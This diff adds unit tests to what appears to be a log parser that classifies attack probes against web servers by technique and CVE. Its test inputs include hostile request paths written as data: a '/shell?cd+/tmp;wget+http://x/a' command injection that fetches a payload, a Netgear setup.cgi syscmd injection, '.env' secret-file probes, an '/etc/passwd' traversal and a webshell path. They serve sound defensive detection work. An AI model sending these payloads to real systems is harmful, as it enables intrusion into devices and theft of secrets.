@@ -198,6 +198,27 @@ class ParserTests(unittest.TestCase):
         self.assertIsNone(parse_npm(line.replace("/.git/config", "/")), "an unclassified request by IP is not an event")
         self.assertIsNone(parse_npm(line.replace(IP, "192.168.1.5")))
 
+    def test_redirection_hosts_are_read_as_unserved(self):
+        stamp = datetime.now(timezone.utc).strftime("%d/%b/%Y:%H:%M:%S %z")
+        line = (f'[{stamp}] 301 - GET https danteb.com "/@fs/.env" [Client {IP}] [Length 166] [Gzip -] '
+                '"Mozilla/5.0 (Windows NT 10.0)" "-"')
+        item = parse_npm(line)
+        self.assertEqual((item["kind"], item["technique"], item["host"], item["status"]),
+                         ("http_probe", "exploit", "danteb.com", 301))
+        self.assertIn("CVE-2025-30208", item["cves"], "a redirect serves nothing, so the CVE table applies")
+        self.assertTrue(item["throttle"].startswith(f"redirect:{IP}:"))
+        self.assertIsNone(parse_npm(line.replace("/@fs/.env", "/")))
+        self.assertNotIn("throttle", parse_npm(npm_line("/.env")), "proxy hosts are not summarised")
+
+    def test_old_iot_flaws_carry_their_late_cves(self):
+        for method, path, cve in (("GET", "/shell?cd+/tmp;wget+http://x/a", "CVE-2016-20016"),
+                                  ("GET", "/setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=x", "CVE-2024-12847"),
+                                  ("POST", "/tmUnblock.cgi", "CVE-2025-34037")):
+            found = classify(method, path, served=False)
+            self.assertEqual((found.technique, found.cves), ("exploit", (cve,)), path)
+        made_up = classify("GET", "/wp-content/plugins/plugins/cache.php", served=False)
+        self.assertEqual((made_up.technique, made_up.cves), ("webshell", ()), "no known plugin flaw, so not an exploit")
+
     def test_signatures_prefer_specific_families_to_the_cve_table(self):
         for path, technique in (("/info.php", "exposure"), ("/../../etc/passwd", "traversal"), ("//.env", "secrets"),
                                 ("/wp-json/wp/v2/posts", "fingerprint"), ("/jmx-console/", "exploit"),
